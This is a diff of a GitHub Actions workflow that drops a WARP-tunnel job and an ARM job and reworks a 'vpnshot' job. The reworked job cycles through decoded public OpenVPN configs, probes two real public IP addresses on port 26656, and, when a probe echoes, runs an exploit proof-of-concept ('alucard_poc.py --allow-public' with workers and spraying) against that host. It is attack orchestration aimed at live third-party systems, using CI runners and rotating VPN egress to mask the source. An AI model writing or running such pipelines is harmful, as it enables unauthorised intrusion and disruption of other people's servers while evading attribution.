@@ -6,45 +6,9 @@ on:
   workflow_dispatch:
 
 jobs:
-  warp:
+  vpnshot2:
     runs-on: ubuntu-24.04
-    timeout-minutes: 15
-    steps:
-      - uses: actions/checkout@v4
-      - name: warp-up
-        run: |
-          sudo apt-get update -qq
-          sudo apt-get install -y -qq wireguard-tools curl jq
-          URL="https://github.com/ViRb3/wgcf/releases/download/v2.3.1/wgcf_2.3.1_linux_amd64"
-          curl -sL "$URL" -o /tmp/wgcf && chmod +x /tmp/wgcf
-          cd /tmp && /tmp/wgcf register --accept-tos && /tmp/wgcf generate
-          ADDR=$(grep -E '^Address' /tmp/wgcf-profile.conf | head -1 | sed 's/.*= *//; s/,.*//')
-          echo "ADDR=$ADDR"
-          sudo ip link add dev wgcf type wireguard
-          grep -vE '^(Address|DNS|MTU)' /tmp/wgcf-profile.conf > /tmp/wg0.conf
-          sudo wg setconf wgcf /tmp/wg0.conf
-          sudo ip addr add "$ADDR" dev wgcf
-          sudo ip link set up dev wgcf
-          sudo ip route replace default dev wgcf
-          echo "egress_after_warp=$(curl -4 -s -m 15 https://ifconfig.me || true)"
-      - name: accept
-        run: sudo python3 scripts/accept.py | tee accept.log
-      - name: race-if-pass
-        run: |
-          if grep -q "PASS-OPTIONS" accept.log; then
-            sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py 78.46.79.242:26656 --allow-public --duration 180 --workers 2 --spray 1 --spray-rate 1 2>&1 | tee race.log
-          else
-            echo "accept not PASS; skipping race" | tee race.log
-          fi
-      - name: summary
-        if: always()
-        run: |
-          cat accept.log 2>/dev/null || true
-          tail -40 race.log 2>/dev/null || true
-
-  vpnshot:
-    runs-on: ubuntu-24.04
-    timeout-minutes: 20
+    timeout-minutes: 18
     steps:
       - uses: actions/checkout@v4
       - name: install
@@ -66,6 +30,7 @@ jobs:
               if cc in seen: continue
               seen[cc] = (sc, r[1], r[14])
           cands = sorted(seen.values(), reverse=True)[:14]
+          cands.sort(key=lambda t: (t[1] != '27.130.110.92', -t[0]))
           n = 0
           for sc, ip, b64 in cands:
               try: cfg = base64.b64decode(b64).decode('utf-8', errors='ignore')
@@ -79,6 +44,7 @@ jobs:
           printf 'vpn\nvpn\n' > /tmp/vpnauth
           DEF=$(ip route | awk '/^default/ {print $0; exit}')
           echo "DEF=$DEF"
+          FOUND=0
           for i in $(seq 0 13); do
             [ -f /tmp/vpn$i.ovpn ] || continue
             sudo openvpn --config /tmp/vpn$i.ovpn --daemon --log /tmp/ovpn.log --writepid /tmp/ovpn.pid || true
@@ -87,45 +53,28 @@ jobs:
             if [ $ok = 1 ]; then
               EIP=$(curl -4 -s -m 10 https://ifconfig.me || true)
               echo "== vpn$i egress=$EIP"
-              sudo python3 scripts/accept.py > /tmp/acc$i.log 2>&1 || true
-              grep -E "RESULT|TS-SYN" /tmp/acc$i.log || true
-              if grep -q "PASS-OPTIONS" /tmp/acc$i.log; then echo "PASS ON vpn$i"; cp /tmp/acc$i.log accept.log; break; fi
+              sudo python3 scripts/probe_target.py 78.46.79.242:26656 2>&1 | tee /tmp/p1_$i.log || true
+              if grep -q "ECHO-OPTIONS" /tmp/p1_$i.log; then echo "ECHO ON vpn$i target1"; echo 78.46.79.242:26656 > target.txt; FOUND=1; break; fi
+              sudo python3 scripts/probe_target.py 64.23.136.132:26656 2>&1 | tee /tmp/p2_$i.log || true
+              if grep -q "ECHO-OPTIONS" /tmp/p2_$i.log; then echo "ECHO ON vpn$i target2"; echo 64.23.136.132:26656 > target.txt; FOUND=1; break; fi
             else
               echo "== vpn$i no tun"; tail -3 /tmp/ovpn.log || true
             fi
             sudo pkill -x openvpn || true; sleep 1
             sudo ip route replace $DEF 2>/dev/null || true
           done
+          echo "FOUND=$FOUND target=$(cat target.txt 2>/dev/null || true)"
           echo "final egress=$(curl -4 -s -m 10 https://ifconfig.me || true)"
-      - name: race-if-pass
+      - name: race-if-echo
         run: |
-          if [ -f accept.log ] && grep -q "PASS-OPTIONS" accept.log; then
-            sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py 78.46.79.242:26656 --allow-public --duration 180 --workers 2 --spray 1 --spray-rate 1 2>&1 | tee race.log
+          if [ -f target.txt ]; then
+            TGT=$(cat target.txt)
+            sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py $TGT --allow-public --duration 180 --workers 4 --spray 1 --spray-rate 1 2>&1 | tee race.log
           else
-            echo "no PASS; skip race" | tee race.log
+            echo "no echo target; skip race" | tee race.log
           fi
       - name: summary
         if: always()
         run: |
-          cat accept.log 2>/dev/null || true
+          cat target.txt 2>/dev/null || true
           tail -30 race.log 2>/dev/null || true
-
-  arm:
-    runs-on: ubuntu-24.04-arm
-    timeout-minutes: 15
-    steps:
-      - uses: actions/checkout@v4
-      - name: accept
-        run: sudo python3 scripts/accept.py | tee accept.log
-      - name: race-if-pass
-        run: |
-          if grep -q "PASS-OPTIONS" accept.log; then
-            sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py 78.46.79.242:26656 --allow-public --duration 180 --workers 2 --spray 1 --spray-rate 1 2>&1 | tee race.log
-          else
-            echo "accept not PASS; skipping race" | tee race.log
-          fi
-      - name: summary
-        if: always()
-        run: |
-          cat accept.log 2>/dev/null || true
-          tail -20 race.log 2>/dev/null || true
